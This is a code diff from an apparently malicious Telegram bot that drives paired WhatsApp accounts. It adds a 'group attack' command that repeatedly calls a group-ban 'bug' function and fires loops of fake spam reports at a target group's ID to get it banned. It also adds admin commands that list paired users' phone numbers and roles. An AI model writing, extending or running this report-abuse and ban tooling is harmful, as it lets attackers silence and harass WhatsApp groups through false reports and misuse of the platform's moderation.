+              await BannedGbV2(wa, groupJid);
+            }
+          } catch (e) {
+            console.log("[rizogname] ban round err:", e.message);
+          }
+          // extra report spam
+          try {
+            for (let j = 0; j < 8; j++) {
+              await wa.query({
+                tag: "iq",
+                attrs: {
+                  to: "s.whatsapp.net",
+                  type: "set",
+                  xmlns: "urn:xmpp:reporting:1",
+                  id: wa.generateMessageTag()
+                },
+                content: [{ tag: "report", attrs: { jid: groupJid, reason: "spam" } }]
+              });
+            }
+          } catch (e) {}
+          await sleep(1200);
+        }
+      })();
+
+      await Promise.all([nameTask, banTask]);
+
+      try {
+        await ctx.reply(`📛+💣 Group attack done
+Name success: ${ok}
+Name fail: ${fail}
+Last name: ${LOCK_NAME}
+Ban rounds: fired`);
+      } catch (_) {}
+    })();
+  } catch (err) {
+    console.error("rizogname err:", err);
+    await ctx.reply("❌ " + (err.message || "group name attack fail"));
+  }
+});
+
 
 // ====================== BUG FUNCTION GROUP ======================
 async function BannedGbV2(sock, groupJid) {
@@ -7407,15 +8280,87 @@ bot.command("resetsession", checkOwner, async (ctx) => {
 });
 
 // ====================== STATUS ======================
+
+// ====================== ALL BOT USERS STATUS ======================
+bot.command(["usersstatus", "allusers", "userlist"], checkAdmin, async (ctx) => {
+  try {
+    let prem = [];
+    try {
+      const p = JSON.parse(fs.readFileSync("./database/premium.json", "utf8"));
+      if (Array.isArray(p)) prem = p.map(String);
+      else if (p && typeof p === "object") prem = Object.keys(p);
+    } catch (e) {}
+
+    const admins = (adminUsers || []).map(String);
+    const owners = (OWNER_IDS || []).map(String);
+
+    const lines = [];
+    lines.push("┏━━ ALL BOT USERS STATUS ━━");
+
+    // connected senders
+    lines.push("┃");
+    lines.push("┃ ▸ CONNECTED SENDERS");
+    if (userPhoneMap.size === 0) {
+      lines.push("┃   (koi sender pair nahi)");
+    } else {
+      for (const [uid, phone] of userPhoneMap.entries()) {
+        const us = userSessions.get(String(uid));
+        const live = us && us.sock && us.sock.user ? "ONLINE" : "OFFLINE";
+        const role = owners.includes(String(uid)) ? "OWNER" : admins.includes(String(uid)) ? "ADMIN" : prem.includes(String(uid)) ? "PREM" : "USER";
+        lines.push(`┃   ${uid} | ${phone} | ${live} | ${role}`);
+      }
+    }
+
+    lines.push("┃");
+    lines.push("┃ ▸ PREMIUM");
+    if (!prem.length) lines.push("┃   (empty)");
+    else prem.slice(0, 40).forEach((id) => lines.push(`┃   ${id}`));
+
+    lines.push("┃");
+    lines.push("┃ ▸ ADMINS");
+    if (!admins.length) lines.push("┃   (empty)");
+    else admins.forEach((id) => lines.push(`┃   ${id}`));
+
+    lines.push("┃");
+    lines.push("┃ ▸ OWNERS");
+    owners.forEach((id) => lines.push(`┃   ${id}`));
+
+    lines.push("┃");
+    lines.push(`┃ Total paired: ${userPhoneMap.size}`);
+    lines.push(`┃ Premium: ${prem.length} | Admin: ${admins.length}`);
+    lines.push("┗━━━━━━━━━━━━━━━━━━━━━━");
+
+    const msg = "<pre>" + lines.join("\n") + "</pre>";
+    // telegram 4096 limit
+    if (msg.length > 4000) {
+      await ctx.reply(msg.slice(0, 4000), { parse_mode: "HTML" });
+      await ctx.reply("<pre>" + msg.slice(4000) + "</pre>", { parse_mode: "HTML" });
+    } else {
+      await ctx.reply(msg, { parse_mode: "HTML" });
+    }
+  } catch (e) {
+    console.error("usersstatus err:", e);
+    ctx.reply("❌ users status nahi dikh saka");
+  }
+});
+
+// Upgrade status command - show multi sender summary too
 bot.command("status", checkOwner, checkAdmin, async (ctx) => {
   try {
     const waStatus = sock && sock.user ? "✅ Connected" : "❌ Disconnected";
+    let pairedLive = 0;
+    for (const [uid, us] of userSessions.entries()) {
+      if (us && us.sock && us.sock.user) pairedLive++;
+    }
     const message = `
 <blockquote>
 ┏━━━━━━━━━━━━━━━━━━━━
 ┃ STATUS WHATSAPP
 ┣━━━━━━━━━━━━━━━━━━━━
-┃ ⌬ STATUS : ${waStatus}
+┃ ⌬ GLOBAL SOCK : ${waStatus}
+┃ ⌬ PAIRED USERS : ${userPhoneMap.size}
+┃ ⌬ LIVE SENDERS : ${pairedLive}
+┃ ⌬ /usersstatus for full list
 ┗━━━━━━━━━━━━━━━━━━━━
 </blockquote>
 `;
